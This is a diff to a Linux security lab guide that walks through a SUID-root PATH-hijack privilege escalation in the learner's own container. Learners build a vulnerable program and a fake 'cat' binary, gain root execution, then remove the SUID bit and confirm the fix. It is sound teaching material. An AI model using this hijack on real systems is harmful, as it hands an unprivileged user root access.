@@ -215,33 +215,35 @@ su - alice -c 'strace -e trace=execve,setuid,setgid /usr/local/bin/whoami_suid' 
 
 ## Part C — Advanced (Thu): a misconfiguration leaks privilege — spot it, then fix it (~30 min)
 
-Small scope, your own container: you'll plant one classic misconfiguration, see *why* it's dangerous, then remove it. The point is recognition and the fix — not an attack playbook.
+Small scope, your own container. You'll build one classic misconfiguration, watch a normal user turn it into **root** code execution, then close it and prove it's shut.
 
-### C1. Plant the misconfiguration
+**The flaw in one sentence:** a SUID-root program that runs another command **by a bare name** (no absolute path) trusts whatever `PATH` the caller supplies — so a normal user can point `PATH` at *their* version of that command, which then runs as root.
 
-A SUID-root program that runs another command **by name** (not full path) trusts the caller's `PATH` — and that's the flaw. `demo/runlog.c` is such a program: as root, it runs `cat` **by a bare name** via `execlp()` while SUID. Build it:
+### C1 — Build the target (the vulnerable program)
+
+`demo/runlog.c` is SUID-root and runs `cat` by bare name via `execlp("cat", …)`:
 
 ```bash
 cd ~/demo
 gcc runlog.c -o runlog
-chown root:root runlog
-chmod 4755 runlog
-ls -l runlog                       # -rwsr-xr-x root root — SUID-root; note the 's'
+chown root:root runlog                 # owner root — required for "SUID-root" to mean root
+chmod 4755 runlog                      # 4000 = SUID, 755 = rwxr-xr-x
 install -m 4755 runlog /usr/local/bin/runlog
-touch /var/log/app.log
+touch /var/log/app.log                 # the (empty) log it reads
+ls -l /usr/local/bin/runlog            # VERIFY: -rwsr-xr-x  ← the 's' MUST be here
 ```
+> The `s` is the whole point of the target: `runlog` runs as **root** no matter who launches it. No `s` → nothing below will escalate.
 
-### C2. First the normal behaviour, then the hijack (as alice)
+Confirm it behaves normally when run honestly:
 
 ```bash
-# Normal: alice runs it with a normal PATH — it just cats the (empty) log, as intended.
 su - alice -c '/usr/local/bin/runlog; echo "exit $?"'
 ```
-> **You should see:** nothing from the log (it's empty) and `exit 0` — the program doing its intended job.
+> **You should see:** nothing (the log is empty) and `exit 0` — the program doing its intended job.
 
-> **Before you attack, confirm the target is armed:** `ls -l /usr/local/bin/runlog` must show the `s` (`-rwsr-xr-x`). If you already removed it in C3 and are re-running, re-arm it first with `chmod u+s /usr/local/bin/runlog` — without the `s`, the attack can't elevate and you'll just see `EUID=1000`.
+### C2 — Build the weapon (alice's fake `cat`)
 
-Now the attack. Because `runlog` calls `cat` **by name** while running as root, alice puts her *own* `cat` earlier in `PATH`. Her fake `cat` must be a **compiled binary** (not a bash script — see the note), and it just reports the identity it runs as (a real attacker would spawn a root shell):
+As **alice**, create a program literally named `cat` that reports the identity it runs as (a real attacker would spawn a root shell here). It must be a **compiled binary**, not a shell script:
 
 ```bash
 su - alice -c '
@@ -249,29 +251,42 @@ su - alice -c '
   cat > /home/alice/evil/cat.c <<EOF
 #include <stdio.h>
 #include <unistd.h>
-int main(void){ printf("[demo] I ran as EUID=%d — a real attacker would spawn a root shell here\n",(int)geteuid()); return 0; }
+int main(void){ printf("[demo] I ran as EUID=%d\n",(int)geteuid()); return 0; }
 EOF
   gcc /home/alice/evil/cat.c -o /home/alice/evil/cat
-  PATH=/home/alice/evil:$PATH /usr/local/bin/runlog
+  file /home/alice/evil/cat            # VERIFY: ELF ... executable  (a real binary, not a script)
 '
 ```
-> **You should see:** `[demo] I ran as EUID=0 ...`. Alice got **root-level code execution** out of a program meant only to read a log. The bug was never "cat" — it was **SUID + trusting PATH**, the pattern behind a large share of real Linux privilege escalations.
->
-> **Why a compiled binary and not a `#!/bin/bash` script?** A bash payload prints `EUID=1000`, not `0` — because **bash drops set-user-ID privileges on startup** (resets euid to the real uid unless launched with `-p`). A compiled binary doesn't drop, so it faithfully shows the `euid 0` that `runlog` hands it. (This is also why `runlog` uses `execlp()` and **not** `system("cat …")`: on Debian/Ubuntu `/bin/sh` is **dash, which likewise drops setuid privileges**, so a `system()` version would self-mitigate — the child would run as the real user. A direct `exec*` of a bare name is the realistic exploitable pattern.)
+> **Why a compiled binary, not `#!/bin/bash`?** A bash payload prints `EUID=1000`, not `0` — because **bash drops set-user-ID privileges on startup** (resets euid→ruid unless run with `-p`). A compiled C program doesn't drop, so it faithfully shows the `euid 0` that `runlog` hands it.
 
-### C3. Fix it, then PROVE it's closed
+### C3 — Run the attack
+
+alice puts her `evil` directory **first** in `PATH`, so `runlog`'s `execlp("cat", …)` finds *her* `cat` before `/usr/bin/cat`:
 
 ```bash
-ls -l /usr/local/bin/runlog        # BEFORE: -rwsr-xr-x (has the 's')
-chmod u-s /usr/local/bin/runlog    # Fix 1 (best): drop the SUID bit it never needed
-ls -l /usr/local/bin/runlog        # AFTER : -rwxr-xr-x (no 's')
-
-# Re-run the EXACT same hijack — it must no longer be root:
+ls -l /usr/local/bin/runlog            # VERIFY the 's' is still present (re-arm if needed: chmod u+s /usr/local/bin/runlog)
 su - alice -c 'PATH=/home/alice/evil:$PATH /usr/local/bin/runlog'
 ```
-> **You should see:** `[demo] I ran as EUID=1000 ...` — alice's `cat` still runs, but now as **alice**, not root. The leak is closed because the program no longer runs as root. **Removing an unnecessary SUID bit is the single highest-value Linux hardening action.**
+> **You should see:** `[demo] I ran as EUID=0`. A program meant only to read a log just gave a normal user **root**. The chain: `runlog` (euid 0) → `execlp("cat")` searches `PATH` → finds `/home/alice/evil/cat` first → runs it, and nothing drops the privilege, so her code runs **as root**. The bug was never `cat` — it was **SUID + a bare command name + an inherited PATH**.
+
+### C4 — Fix it, and prove it's closed
+
+```bash
+ls -l /usr/local/bin/runlog            # BEFORE: -rwsr-xr-x (the 's')
+chmod u-s /usr/local/bin/runlog        # Fix 1 (best): drop the SUID bit it never needed
+ls -l /usr/local/bin/runlog            # AFTER : -rwxr-xr-x (no 's')
+su - alice -c 'PATH=/home/alice/evil:$PATH /usr/local/bin/runlog'   # the EXACT same attack
+```
+> **You should see:** `[demo] I ran as EUID=1000`. The identical attack now runs as **alice**, not root — because `runlog` no longer runs as root. **Removing an unnecessary SUID bit is the single highest-value Linux hardening action.**
 >
-> **Two more fixes (defence in depth):** call programs by **absolute path** and scrub the environment (`demo/runlog_fixed.c` does both), and mount `/home` and `/tmp` **`noexec`** so a planted binary can't execute at all.
+> **Two deeper fixes (defence in depth):** make the program call `cat` by its **absolute path** (`/usr/bin/cat`) and scrub the environment, so `PATH` can't redirect it (`demo/runlog_fixed.c` does both); and mount `/home` and `/tmp` **`noexec`** so a planted binary can't execute at all.
+
+**The two conditions the whole attack needs — miss either and you get `EUID=1000`:**
+
+1. the program actually runs as root (the SUID **`s`**), and
+2. nothing in the chain drops that privilege — i.e. a **direct `exec*` of a bare name** *and* a **compiled payload**. (A shell anywhere — `system()`/dash, or a `#!/bin/bash` payload — drops it. You proved all of these the hard way.)
+
+This is STRIDE's **E — Elevation of Privilege** made concrete, and exactly the kind of finding your Week-2 threat model exists to catch.
 
 ---
 
